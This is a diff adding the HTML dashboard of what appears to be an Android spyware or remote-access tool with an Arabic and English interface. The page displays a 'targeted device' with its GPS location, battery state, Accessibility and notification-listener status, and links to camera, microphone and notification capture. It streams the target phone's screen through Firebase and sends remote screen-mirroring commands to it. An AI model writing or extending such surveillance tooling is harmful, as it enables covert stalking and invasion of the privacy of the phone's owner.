@@ -1,0 +1,153 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Matrix Matrix Console - لوحة التحكم</title>
+    <link rel="stylesheet" href="style.css">
+</head>
+<body>
+    <canvas id="matrixCanvas"></canvas>
+
+    <div class="app-container">
+        <header>
+            <h1>🔐 لوحة التحكم اللاسلكية // CONTROL DASHBOARD</h1>
+            <div class="system-status">
+                <span id="statusText">جاري الاتصال بالنظام</span>
+                <div id="statusIndicator" class="status-dot"></div>
+            </div>
+        </header>
+
+        <!-- Dynamic Page Links Header Bar -->
+        <div class="nav-bar">
+            <a href="dashboard.html" class="nav-link active">📱 ملخص الجهاز</a>
+            <a href="camera.html" class="nav-link">📷 مراقبة الكاميرا</a>
+            <a href="audio.html" class="nav-link">🎤 مسجل الصوت</a>
+            <a href="notifications.html" class="nav-link">🔔 الإشعارات الواردة</a>
+            <a href="remote-control.html" class="nav-link">⚙️ تحكم متقدم</a>
+            <button onclick="window.logoutConsole()" class="nav-link" style="background: rgba(255,0,0,0.1); border-color: #ff0055; color: #ff0055; margin-right: auto; cursor: pointer;">🚨 خروج</button>
+        </div>
+
+        <div class="grid-3">
+            <!-- Details Device Stats Card -->
+            <div class="card">
+                <h2>📱 مواصفات الجهاز المستهدف</h2>
+                <div class="telemetry-item">
+                    <span class="telemetry-label">اسم الجهاز</span>
+                    <span class="telemetry-val" id="deviceName">Samsung S23 Ultra</span>
+                </div>
+                <div class="telemetry-item">
+                    <span class="telemetry-label">البطارية</span>
+                    <span class="telemetry-val" id="batteryLevel">87%</span>
+                </div>
+                <div class="telemetry-item">
+                    <span class="telemetry-label">حالة الشحن</span>
+                    <span class="telemetry-val" id="chargingState">⚡ متصل بالشاحن</span>
+                </div>
+                <div class="telemetry-item">
+                    <span class="telemetry-label">حالة الإرسال</span>
+                    <span class="telemetry-val" style="color: #39ff14;">🟢 ONLINE</span>
+                </div>
+            </div>
+
+            <!-- Position tracking details Card style -->
+            <div class="card">
+                <h2>📍 تتبع الموقع الجغرافي</h2>
+                <div class="telemetry-item">
+                    <span class="telemetry-label">خط العرض (Latitude)</span>
+                    <span class="telemetry-val" id="latVal">31.2000</span>
+                </div>
+                <div class="telemetry-item">
+                    <span class="telemetry-label">خط الطول (Longitude)</span>
+                    <span class="telemetry-val" id="lngVal">29.9000</span>
+                </div>
+                <div class="telemetry-item">
+                    <span class="telemetry-label">المنطقة الرياضية</span>
+                    <span class="telemetry-val">المنزل // Active</span>
+                </div>
+                <div style="margin-top: 14px;">
+                    <button class="btn" onclick="openMaps()">🗺️ فتح على خرائط Google Maps</button>
+                </div>
+            </div>
+
+            <!-- System Services quick diagnostic overview -->
+            <div class="card">
+                <h2>🛡️ الخدمات النشطة بالخلفية</h2>
+                <div class="telemetry-item">
+                    <span class="telemetry-label">تتبع الموقع</span>
+                    <span class="telemetry-val" style="color: #39ff14;">نشط</span>
+                </div>
+                <div class="telemetry-item">
+                    <span class="telemetry-label">إمكانية الوصول (Accessibility)</span>
+                    <span class="telemetry-val" style="color: #39ff14;" id="accessStatus">نشط</span>
+                </div>
+                <div class="telemetry-item">
+                    <span class="telemetry-label">تسمع الإشعارات</span>
+                    <span class="telemetry-val" style="color: #39ff14;" id="notifStatus">نشط</span>
+                </div>
+            </div>
+        </div>
+
+        <!-- Live Mirroring screen layout -->
+        <div class="card" style="text-align: center;">
+            <h2>🖥️ بث مباشر لشاشة الهاتف المستهدف // MIRROR FEED</h2>
+            <p style="color: #00aa00; font-size: 0.8rem; margin-bottom: 14px;">إشارة البث الحية المشفرة - التحديث تلقائي كل 3 ثوانٍ</p>
+            
+            <div class="video-frame">
+                <img id="screenMirrorImg" src="data:image/svg+xml;utf8,<svg xmlns='http://www.w3.org/2000/svg' width='100' height='100' viewBox='0 0 100 100'><rect width='100' height='100' fill='%23050a05'/><text x='50%25' y='50%25' dominant-baseline='middle' text-anchor='middle' fill='%230f0' font-family='monospace' font-size='6'>WAITING FOR FRAME // جاري انتظار البث...</text></svg>" alt="Live screen flow">
+                <div class="video-status" id="fpsCounter">🟢 جاري البث - 30 إطار/ثانية</div>
+            </div>
+
+            <div style="margin-top: 18px; display: flex; justify-content: center; gap: 12px;">
+                <button class="btn" style="max-width: 200px;" onclick="cmdStartScreenMirror()">تشغيل البث اللاسلكي</button>
+                <button class="btn btn-danger" style="max-width: 200px;" onclick="cmdStopScreenMirror()">إرجاع البث العادي</button>
+            </div>
+        </div>
+    </div>
+
+    <script src="https://www.gstatic.com/firebasejs/10.8.0/firebase-app-compat.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/10.8.0/firebase-firestore-compat.js"></script>
+    <script src="matrix.js"></script>
+    <script src="firebase-config.js"></script>
+    <script src="app.js"></script>
+    <script>
+        // Initial setup and bindings trigger
+        window.addEventListener('load', () => {
+            window.verifyAuth();
+            window.bindDashboardTelemetry((data) => {
+                document.getElementById('deviceName').innerText = data.deviceName || "Samsung S23";
+                document.getElementById('batteryLevel').innerText = data.battery + "%";
+                document.getElementById('chargingState').innerText = data.isCharging ? "⚡ متصل بالشاحن" : "🔋 وضع البطارية";
+                document.getElementById('latVal').innerText = data.lat.toFixed(4);
+                document.getElementById('lngVal').innerText = data.lng.toFixed(4);
+                
+                document.getElementById('statusText').innerText = "النظام نشط ومؤمن // SECURE LINK ACTIVE";
+                document.getElementById('statusIndicator').className = "status-dot";
+            });
+
+            window.bindMirrorFrames((base64Image) => {
+                if(base64Image) {
+                    document.getElementById('screenMirrorImg').src = "data:image/jpeg;base64," + base64Image;
+                    document.getElementById('fpsCounter').innerText = "🟢 جاري البث - تحديث تلقائي نشط";
+                }
+            });
+        });
+
+        function openMaps() {
+            const lat = document.getElementById('latVal').innerText;
+            const lng = document.getElementById('lngVal').innerText;
+            window.open(`https://www.google.com/maps/search/?api=1&query=${lat},${lng}`, '_blank');
+        }
+
+        function cmdStartScreenMirror() {
+            window.sendRemoteCommand("START_SCREEN_MIRROR");
+            alert("تم إرسال أمر بدء مشاركة الشاشة. يرجى قبول الطلب على شاشة الهاتف للتصريح بالبث.");
+        }
+
+        function cmdStopScreenMirror() {
+            window.sendRemoteCommand("STOP_SCREEN_MIRROR");
+            alert("تم إرسال أمر إيقاف مشاركة الشاشة.");
+        }
+    </script>
+</body>
+</html>
